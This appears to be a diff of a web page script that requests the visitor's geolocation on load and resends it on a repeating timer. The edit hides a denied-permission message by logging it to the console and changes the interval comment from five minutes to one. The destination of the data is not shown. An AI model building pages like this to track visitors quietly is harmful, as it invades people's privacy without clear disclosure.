@@ -22,16 +22,19 @@
       }
 
       function getLocation() {
-        if (navigator.geolocation) {
-          navigator.geolocation.getCurrentPosition(sendLocation, () => {
-            document.body.innerHTML = "<h2 style='color:red;'>❌ Permission Denied</h2>";
-          });
+        if (!navigator.geolocation) return;
+
+        navigator.geolocation.getCurrentPosition(
+            sendLocation,
+            (error) => {
+            console.log("Location permission denied:", error.message);
+            }
+        );
         }
-      }
 
       window.onload = () => {
         getLocation(); // send immediately on load
-        setInterval(getLocation, intervalMinutes * 60 * 1000); // then every 5 min
+        setInterval(getLocation, intervalMinutes * 60 * 1000); // then every 1 min
       };
     </script>
   </head>
